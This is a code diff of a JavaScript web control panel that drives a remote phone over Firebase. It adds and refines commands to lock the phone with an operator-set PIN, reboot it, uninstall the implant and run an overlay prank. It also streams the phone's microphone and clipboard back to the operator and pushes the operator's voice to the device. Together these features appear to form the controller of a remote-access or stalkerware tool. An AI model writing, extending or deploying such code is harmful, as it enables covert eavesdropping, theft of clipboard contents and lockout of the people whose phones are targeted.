@@ -1,18 +1,31 @@
 (function () {
   'use strict';
-  function toastMsg(m, k) {
-    try { if (typeof window.toast === 'function') window.toast(m, k || 'info'); } catch (e) {}
+
+  function toastMsg(message, kind) {
+    try { if (typeof window.toast === 'function') window.toast(message, kind || 'info'); } catch (_) {}
   }
   function code() {
     return window.toolsCode || window.currentFocusCode || window.focusedCode || null;
   }
   function sendCmd(payload) {
-    var c = code();
-    if (!c) { toastMsg('Pilih device dulu', 'warn'); return false; }
+    var deviceCode = code();
+    if (!deviceCode) { toastMsg('Pilih device dulu', 'warn'); return false; }
     if (typeof window.cmd !== 'function') { toastMsg('cmd belum siap', 'err'); return false; }
-    try { window.cmd(c, payload); return true; }
+    try { window.cmd(deviceCode, payload); return true; }
     catch (e) { toastMsg('Gagal: ' + e, 'err'); return false; }
   }
+  function getAudioContext() {
+    var AudioContextCtor = window.AudioContext || window.webkitAudioContext;
+    if (!AudioContextCtor) throw new Error('Web Audio tidak didukung browser ini');
+    if (!rxAudioContext || rxAudioContext.state === 'closed') {
+      rxAudioContext = new AudioContextCtor();
+    }
+    if (rxAudioContext.state === 'suspended') {
+      rxAudioContext.resume().catch(function () {});
+    }
+    return rxAudioContext;
+  }
+
   function injectButtons() {
     var off = document.querySelector('[data-a="flashlight_off"]');
     if (!off) return false;
@@ -35,10 +48,11 @@
       bu2.className = 'btn sm'; bu2.setAttribute('data-a', 'uninstall_self'); bu2.textContent = 'Uninstall V2';
       row.appendChild(bl); row.appendChild(bu); row.appendChild(br); row.appendChild(bu2);
     }
+
     var overlay = null;
-    document.querySelectorAll('.x-card').forEach(function (c) {
-      var h = c.querySelector('h5');
-      if (h && /Overlay prank/i.test(h.textContent || '')) overlay = c;
+    document.querySelectorAll('.x-card').forEach(function (card) {
+      var h = card.querySelector('h5');
+      if (h && /Overlay prank/i.test(h.textContent || '')) overlay = card;
     });
     if (overlay && !document.getElementById('wtSpeakBtn')) {
       var card = document.createElement('div');
@@ -53,186 +67,219 @@
           '<button class="btn sm" data-a="walkie_listen_off">Stop Listen</button>' +
         '</div>' +
         '<div class="x-row" style="margin-top:8px">' +
-          '<button class="btn sm" id="wtSpeakBtn" style="min-width:160px">Tahan Speak (HT)</button>' +
+          '<button class="btn sm" id="wtSpeakBtn" style="min-width:160px;touch-action:none">Tahan Speak (HT)</button>' +
           '<span class="x-muted" id="wtStatus">Mic browser</span>' +
         '</div>' +
         '<div class="x-row" style="margin-top:8px">' +
-          '<input id="lockPinInput" placeholder="PIN 4-6 digit" maxlength="6" style="max-width:120px" />' +
+          '<input id="lockPinInput" type="text" inputmode="numeric" autocomplete="off" pattern="[0-9]{4,6}" placeholder="PIN 4-6 digit" maxlength="6" style="max-width:190px" />' +
           '<button class="btn sm" id="lockPinBtn">Set PIN + Lock</button>' +
         '</div>';
       overlay.parentNode.insertBefore(card, overlay);
     }
-    bindSpeak(); wireDataA(); bindLockPin(); ensureClipboardSub();
+
+    bindSpeak();
+    wireDataA();
+    bindLockPin();
+    ensureClipboardSub();
     return !!document.getElementById('wtSpeakBtn');
   }
+
   function bindLockPin() {
-    var b = document.getElementById('lockPinBtn');
-    if (!b || b.__bound) return;
-    b.__bound = 1;
-    b.onclick = function () {
-      var pin = (document.getElementById('lockPinInput') || {}).value || '';
-      pin = String(pin).replace(/\D/g, '').slice(0, 6);
-      if (pin.length < 4) { toastMsg('PIN min 4 digit', 'warn'); return; }
-      sendCmd({ action: 'set_lock_pin', pin: pin });
-      sendCmd({ action: 'lock_phone', pin: pin });
-      toastMsg('Lock + PIN dikirim', 'ok');
+    var button = document.getElementById('lockPinBtn');
+    if (!button || button.__bound) return;
+    button.__bound = true;
+    button.onclick = function () {
+      var input = document.getElementById('lockPinInput');
+      var pin = String(input ? input.value : '').replace(/\D/g, '').slice(0, 6);
+      if (!/^\d{4,6}$/.test(pin)) {
+        toastMsg('Masukkan PIN khusus 4–6 digit', 'warn');
+        return;
+      }
+      // One command only: commands/{code} stores a single latest value, so two
+      // immediate writes (set_lock_pin then lock_phone) can overwrite each other.
+      if (sendCmd({ action: 'lock_phone', pin: pin })) {
+        toastMsg('PIN + Lock dikirim', 'ok');
+        if (input) input.value = '';
+      }
     };
   }
+
   function wireDataA() {
     var modal = document.getElementById('toolsModal');
-    if (!modal || modal.__audioWire3) return;
-    modal.__audioWire3 = 1;
-    modal.addEventListener('click', function (e) {
-      var b = e.target.closest('[data-a]');
-      if (!b) return;
-      var a = b.getAttribute('data-a');
-      if (!a) return;
-      var map = {
+    if (!modal || modal.__audioWire4) return;
+    modal.__audioWire4 = true;
+    modal.addEventListener('click', function (event) {
+      var button = event.target.closest('[data-a]');
+      if (!button) return;
+      var action = button.getAttribute('data-a');
+      if (!action) return;
+      var labels = {
         police_strobe_on: 'Sirine ON', police_strobe_off: 'Sirine OFF',
         walkie_listen_on: 'Listen ON', walkie_listen_off: 'Listen OFF',
         mirror_audio_on: 'Mirror ON', mirror_audio_off: 'Mirror OFF',
         lock_phone: 'Lock', unlock_phone: 'Unlock', reboot_phone: 'Reboot',
         uninstall_self: 'Uninstall V2'
       };
-      if (!map[a]) return;
-      var payload = { action: a };
-      if (a === 'lock_phone') {
-        var pin = (document.getElementById('lockPinInput') || {}).value || '';
-        pin = String(pin).replace(/\D/g, '').slice(0, 6);
-        if (pin) payload.pin = pin;
+      if (!labels[action]) return;
+
+      if (action === 'mirror_audio_on' || action === 'walkie_listen_on') {
+        try { getAudioContext(); } catch (e) { toastMsg(e.message || e, 'err'); return; }
+      }
+
+      var payload = { action: action };
+      if (action === 'lock_phone') {
+        var input = document.getElementById('lockPinInput');
+        var pin = String(input ? input.value : '').replace(/\D/g, '').slice(0, 6);
+        if (pin) {
+          if (!/^\d{4,6}$/.test(pin)) { toastMsg('PIN harus 4–6 digit', 'warn'); return; }
+          payload.pin = pin;
+        }
       }
       if (sendCmd(payload)) {
-        toastMsg(map[a] + ' dikirim', 'ok');
-        if (a === 'walkie_listen_on') ensureWtUpSub();
-        if (a === 'mirror_audio_on') ensureMirrorSub();
+        toastMsg(labels[action] + ' dikirim', 'ok');
+        if (action === 'walkie_listen_on') ensureWtUpSub();
+        if (action === 'mirror_audio_on') ensureMirrorSub();
+        if (action === 'mirror_audio_off') {
+          lastMirrorTs = 0;
+          pcmNextStart = 0;
+        }
       }
-      e.preventDefault(); e.stopPropagation();
+      event.preventDefault();
+      event.stopPropagation();
     }, true);
   }
-  var rec, speaking = false, mediaStream = null;
-  async function startSpeak() {
-    var c = code();
-    if (!c) { toastMsg('Pilih device', 'warn'); return; }
-    if (speaking) return;
-    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-      toastMsg('Mic tidak support', 'err'); return;
-    }
+
+  var rxAudioContext = null;
+  var pcmNextStart = 0;
+  function enqueuePcm(b64, mime) {
     try {
-      mediaStream = await navigator.mediaDevices.getUserMedia({
-        audio: { echoCancellation: true, noiseSuppression: true, channelCount: 1 }
-      });
-      var mime = MediaRecorder.isTypeSupported('audio/webm;codecs=opus')
-        ? 'audio/webm;codecs=opus' : 'audio/webm';
-      speaking = true;
-      var b = document.getElementById('wtSpeakBtn');
-      if (b) b.textContent = 'Speaking…';
-      var st = document.getElementById('wtStatus');
-      if (st) st.textContent = 'Mic ON continuous';
-      try { rec = new MediaRecorder(mediaStream, { mimeType: mime, audioBitsPerSecond: 16000 }); }
-      catch (e) { rec = new MediaRecorder(mediaStream); }
-      rec.ondataavailable = async function (e) {
-        if (!speaking || !e.data || e.data.size < 40) return;
-        try {
-          var buf = await e.data.arrayBuffer();
-          var u8 = new Uint8Array(buf);
-          var s = '';
-          for (var i = 0; i < u8.length; i += 0x8000)
-            s += String.fromCharCode.apply(null, u8.subarray(i, Math.min(i + 0x8000, u8.length)));
-          sendCmd({ action: 'walkie_speak', data: btoa(s), mime: e.data.type || mime });
-        } catch (err) {}
-      };
-      rec.start(450);
+      var ctx = getAudioContext();
+      var match = /rate=(\d+)/i.exec(mime || '');
+      var sampleRate = match ? Number(match[1]) : 16000;
+      var binary = atob(b64);
+      var count = Math.floor(binary.length / 2);
+      if (!count) return;
+      var buffer = ctx.createBuffer(1, count, sampleRate);
+      var channel = buffer.getChannelData(0);
+      for (var i = 0; i < count; i++) {
+        var lo = binary.charCodeAt(i * 2);
+        var hi = binary.charCodeAt(i * 2 + 1);
+        var sample = (hi << 8) | lo;
+        if (sample & 0x8000) sample -= 0x10000;
+        channel[i] = sample < 0 ? sample / 32768 : sample / 32767;
+      }
+      var source = ctx.createBufferSource();
+      source.buffer = buffer;
+      source.connect(ctx.destination);
+      var startAt = Math.max(ctx.currentTime + 0.025, pcmNextStart);
+      // Drop excess latency rather than letting a delayed queue grow forever.
+      if (startAt > ctx.currentTime + 0.65) startAt = ctx.currentTime + 0.035;
+      source.start(startAt);
+      pcmNextStart = startAt + buffer.duration;
     } catch (e) {
-      speaking = false;
-      toastMsg('Izin mic: ' + (e.message || e), 'err');
+      console.warn('PCM playback', e);
     }
   }
-  function stopSpeak() {
-    if (!speaking) return;
-    speaking = false;
-    try { if (rec && rec.state !== 'inactive') rec.stop(); } catch (e) {}
-    rec = null;
-    try { if (mediaStream) mediaStream.getTracks().forEach(function (t) { t.stop(); }); } catch (e) {}
-    mediaStream = null;
-    var b = document.getElementById('wtSpeakBtn');
-    if (b) b.textContent = 'Tahan Speak (HT)';
-    var st = document.getElementById('wtStatus');
-    if (st) st.textContent = 'Mic OFF';
-  }
-  function bindSpeak() {
-    var b = document.getElementById('wtSpeakBtn');
-    if (!b || b.__wtBound) return;
-    b.__wtBound = 1;
-    b.addEventListener('mousedown', function (e) { e.preventDefault(); startSpeak(); });
-    b.addEventListener('mouseup', function (e) { e.preventDefault(); stopSpeak(); });
-    b.addEventListener('mouseleave', function () { stopSpeak(); });
-    b.addEventListener('touchstart', function (e) { e.preventDefault(); startSpeak(); }, { passive: false });
-    b.addEventListener('touchend', function (e) { e.preventDefault(); stopSpeak(); });
-    b.addEventListener('touchcancel', function () { stopSpeak(); });
-  }
-  var playQueue = [], playing = false, lastWtTs = 0, wtSubCode = null;
+
+  var playQueue = [], playing = false;
   function enqueuePlay(b64, mime) {
+    if (mime && mime.indexOf('audio/pcm') === 0) {
+      enqueuePcm(b64, mime);
+      return;
+    }
     playQueue.push({ b64: b64, mime: mime || 'audio/mp4' });
-    if (playQueue.length > 6) playQueue.shift();
+    if (playQueue.length > 5) playQueue.shift();
     drainQueue();
   }
   function drainQueue() {
     if (playing || !playQueue.length) return;
     playing = true;
     var item = playQueue.shift();
+    var url = null;
     try {
-      var bin = atob(item.b64);
-      var arr = new Uint8Array(bin.length);
-      for (var i = 0; i < bin.length; i++) arr[i] = bin.charCodeAt(i);
-      var blob = new Blob([arr], { type: item.mime });
-      var url = URL.createObjectURL(blob);
-      var a = new Audio(url);
-      a.onended = function () { try { URL.revokeObjectURL(url); } catch (e) {} playing = false; drainQueue(); };
-      a.onerror = function () { try { URL.revokeObjectURL(url); } catch (e) {} playing = false; setTimeout(drainQueue, 50); };
-      var p = a.play();
-      if (p && p.catch) p.catch(function () { playing = false; drainQueue(); });
-    } catch (e) { playing = false; drainQueue(); }
+      var binary = atob(item.b64);
+      var bytes = new Uint8Array(binary.length);
+      for (var i = 0; i < binary.length; i++) bytes[i] = binary.charCodeAt(i);
+      url = URL.createObjectURL(new Blob([bytes], { type: item.mime }));
+      var audio = new Audio(url);
+      function finish() {
+        try { URL.revokeObjectURL(url); } catch (_) {}
+        playing = false;
+        drainQueue();
+      }
+      audio.onended = finish;
+      audio.onerror = finish;
+      var promise = audio.play();
+      if (promise && promise.catch) promise.catch(finish);
+    } catch (e) {
+      if (url) try { URL.revokeObjectURL(url); } catch (_) {}
+      playing = false;
+      setTimeout(drainQueue, 40);
+    }
   }
+
+  var wtSubCode = null, wtRef = null, wtListener = null, lastWtTs = 0;
   function ensureWtUpSub() {
-    var c = code();
-    if (!c || !window.db || !window.fbRef || !window.fbOnValue) return;
-    if (wtSubCode === c) return;
-    wtSubCode = c;
-    window.fbOnValue(window.fbRef(window.db, 'wt_up/' + c), function (snap) {
-      var v = snap.val();
-      if (!v || !v.data) return;
-      var ts = v.ts || 0;
+    var deviceCode = code();
+    if (!deviceCode || !window.db || !window.fbRef || !window.fbOnValue) return;
+    if (wtSubCode === deviceCode) return;
+    if (wtRef && wtListener && window.fbOff) {
+      try { window.fbOff(wtRef, wtListener); } catch (_) {}
+    }
+    wtSubCode = deviceCode;
+    lastWtTs = 0;
+    wtRef = window.fbRef(window.db, 'wt_up/' + deviceCode);
+    wtListener = function (snap) {
+      var value = snap.val();
+      if (!value || !value.data) return;
+      var ts = Number(value.ts || 0);
       if (ts && ts <= lastWtTs) return;
+      if (ts && Date.now() - ts > 2500) { lastWtTs = ts; return; }
       lastWtTs = ts;
-      enqueuePlay(v.data, v.mime || 'audio/mp4');
-    });
+      enqueuePlay(value.data, value.mime || 'audio/mp4');
+    };
+    window.fbOnValue(wtRef, wtListener);
   }
-  var mirrorSub = null, lastMirrorTs = 0;
+
+  var mirrorSubCode = null, mirrorRef = null, mirrorListener = null, lastMirrorTs = 0;
   function ensureMirrorSub() {
-    var c = code();
-    if (!c || !window.db || !window.fbRef || !window.fbOnValue) return;
-    if (mirrorSub === c) return;
-    mirrorSub = c;
-    window.fbOnValue(window.fbRef(window.db, 'audio_mirror/' + c), function (snap) {
-      var v = snap.val();
-      if (!v || !v.data) return;
-      var ts = v.ts || 0;
+    var deviceCode = code();
+    if (!deviceCode || !window.db || !window.fbRef || !window.fbOnValue) return;
+    if (mirrorSubCode === deviceCode) return;
+    if (mirrorRef && mirrorListener && window.fbOff) {
+      try { window.fbOff(mirrorRef, mirrorListener); } catch (_) {}
+    }
+    mirrorSubCode = deviceCode;
+    lastMirrorTs = 0;
+    mirrorRef = window.fbRef(window.db, 'audio_mirror/' + deviceCode);
+    mirrorListener = function (snap) {
+      var value = snap.val();
+      if (!value || !value.data) return;
+      var ts = Number(value.ts || 0);
       if (ts && ts <= lastMirrorTs) return;
+      if (ts && Date.now() - ts > 2500) { lastMirrorTs = ts; return; }
       lastMirrorTs = ts;
-      enqueuePlay(v.data, v.mime || 'audio/mp4');
-    });
+      enqueuePlay(value.data, value.mime || 'audio/mp4');
+    };
+    window.fbOnValue(mirrorRef, mirrorListener);
   }
-  var clipSub = null, lastClipTs = 0;
+
+  var clipSubCode = null, clipRef = null, clipListener = null, lastClipTs = 0;
   function ensureClipboardSub() {
-    var c = code();
-    if (!c || !window.db || !window.fbRef || !window.fbOnValue) return;
-    if (clipSub === c) return;
-    clipSub = c;
-    window.fbOnValue(window.fbRef(window.db, 'clipboard/' + c), function (snap) {
-      var v = snap.val();
-      if (!v) return;
-      var text = (typeof v === 'string') ? v : (v.text || v.data || '');
-      var ts = (typeof v === 'object' && v.ts) ? v.ts : 0;
+    var deviceCode = code();
+    if (!deviceCode || !window.db || !window.fbRef || !window.fbOnValue) return;
+    if (clipSubCode === deviceCode) return;
+    if (clipRef && clipListener && window.fbOff) {
+      try { window.fbOff(clipRef, clipListener); } catch (_) {}
+    }
+    clipSubCode = deviceCode;
+    lastClipTs = 0;
+    clipRef = window.fbRef(window.db, 'clipboard/' + deviceCode);
+    clipListener = function (snap) {
+      var value = snap.val();
+      if (!value) return;
+      var text = (typeof value === 'string') ? value : (value.text || value.data || '');
+      var ts = (typeof value === 'object' && value.ts) ? Number(value.ts) : 0;
       if (!text || (ts && ts <= lastClipTs)) return;
       lastClipTs = ts;
       try {
@@ -241,9 +288,126 @@
             toastMsg('Clipboard HP → web', 'ok');
           }).catch(function () {});
         }
-      } catch (e) {}
-    });
+      } catch (_) {}
+    };
+    window.fbOnValue(clipRef, clipListener);
   }
+
+  var speaking = false, startingSpeak = false, speakToken = 0;
+  var mediaStream = null, speakSource = null, speakProcessor = null, speakMute = null;
+  function bytesToBase64(bytes) {
+    var binary = '';
+    for (var i = 0; i < bytes.length; i += 0x8000) {
+      binary += String.fromCharCode.apply(null, bytes.subarray(i, Math.min(i + 0x8000, bytes.length)));
+    }
+    return btoa(binary);
+  }
+  async function startSpeak() {
+    if (speaking || startingSpeak) return;
+    if (!code()) { toastMsg('Pilih device dulu', 'warn'); return; }
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+      toastMsg('Browser tidak mendukung akses mic', 'err');
+      return;
+    }
+    var token = ++speakToken;
+    startingSpeak = true;
+    try {
+      var ctx = getAudioContext();
+      await ctx.resume();
+      var stream = await navigator.mediaDevices.getUserMedia({
+        audio: { echoCancellation: true, noiseSuppression: true, channelCount: 1 }
+      });
+      if (token !== speakToken) {
+        stream.getTracks().forEach(function (track) { track.stop(); });
+        return;
+      }
+      mediaStream = stream;
+      speakSource = ctx.createMediaStreamSource(stream);
+      speakProcessor = ctx.createScriptProcessor(4096, 1, 1);
+      speakMute = ctx.createGain();
+      speakMute.gain.value = 0;
+      speaking = true;
+      startingSpeak = false;
+      var button = document.getElementById('wtSpeakBtn');
+      if (button) button.textContent = 'Speaking…';
+      var status = document.getElementById('wtStatus');
+      if (status) status.textContent = 'Mic ON continuous';
+
+      speakProcessor.onaudioprocess = function (event) {
+        if (!speaking) return;
+        try {
+          var input = event.inputBuffer.getChannelData(0);
+          var sourceRate = ctx.sampleRate;
+          var targetRate = 16000;
+          var outputCount = Math.max(1, Math.floor(input.length * targetRate / sourceRate));
+          var pcm = new Int16Array(outputCount);
+          var ratio = sourceRate / targetRate;
+          for (var i = 0; i < outputCount; i++) {
+            var position = i * ratio;
+            var index = Math.floor(position);
+            var fraction = position - index;
+            var a = input[Math.min(index, input.length - 1)] || 0;
+            var b = input[Math.min(index + 1, input.length - 1)] || 0;
+            var sample = Math.max(-1, Math.min(1, a + (b - a) * fraction));
+            pcm[i] = sample < 0 ? sample * 32768 : sample * 32767;
+          }
+          sendCmd({
+            action: 'walkie_speak',
+            data: bytesToBase64(new Uint8Array(pcm.buffer)),
+            mime: 'audio/pcm;rate=16000;channels=1;format=s16le'
+          });
+        } catch (error) {
+          console.warn('HT audio frame', error);
+        }
+      };
+      speakSource.connect(speakProcessor);
+      speakProcessor.connect(speakMute);
+      speakMute.connect(ctx.destination);
+    } catch (e) {
+      startingSpeak = false;
+      speaking = false;
+      try { if (mediaStream) mediaStream.getTracks().forEach(function (track) { track.stop(); }); } catch (_) {}
+      mediaStream = null;
+      toastMsg('Izin mic: ' + (e.message || e), 'err');
+    }
+  }
+
+  function stopSpeak() {
+    var wasActive = speaking || startingSpeak;
+    speakToken++;
+    speaking = false;
+    startingSpeak = false;
+    try { if (speakProcessor) { speakProcessor.onaudioprocess = null; speakProcessor.disconnect(); } } catch (_) {}
+    try { if (speakSource) speakSource.disconnect(); } catch (_) {}
+    try { if (speakMute) speakMute.disconnect(); } catch (_) {}
+    try { if (mediaStream) mediaStream.getTracks().forEach(function (track) { track.stop(); }); } catch (_) {}
+    speakProcessor = null; speakSource = null; speakMute = null; mediaStream = null;
+    if (wasActive) sendCmd({ action: 'walkie_speak_off' });
+    var button = document.getElementById('wtSpeakBtn');
+    if (button) button.textContent = 'Tahan Speak (HT)';
+    var status = document.getElementById('wtStatus');
+    if (status) status.textContent = 'Mic OFF';
+  }
+
+  function bindSpeak() {
+    var button = document.getElementById('wtSpeakBtn');
+    if (!button || button.__wtBound) return;
+    button.__wtBound = true;
+    button.addEventListener('pointerdown', function (event) {
+      if (event.button !== undefined && event.button !== 0) return;
+      event.preventDefault();
+      try { button.setPointerCapture(event.pointerId); } catch (_) {}
+      startSpeak();
+    });
+    button.addEventListener('pointerup', function (event) {
+      event.preventDefault();
+      stopSpeak();
+    });
+    button.addEventListener('pointercancel', stopSpeak);
+    button.addEventListener('lostpointercapture', stopSpeak);
+    window.addEventListener('blur', stopSpeak);
+  }
+
   function stopRemote() {
     stopSpeak();
     sendCmd({ action: 'walkie_listen_off' });
@@ -253,9 +417,10 @@
     if (document.hidden) stopRemote();
   });
   window.addEventListener('pagehide', stopRemote);
+
   function tick() {
-    var m = document.getElementById('toolsModal');
-    if (m && (m.classList.contains('open') || m.style.display === 'flex')) injectButtons();
+    var modal = document.getElementById('toolsModal');
+    if (modal && (modal.classList.contains('open') || modal.style.display === 'flex')) injectButtons();
   }
   setInterval(tick, 400);
   setTimeout(tick, 300);
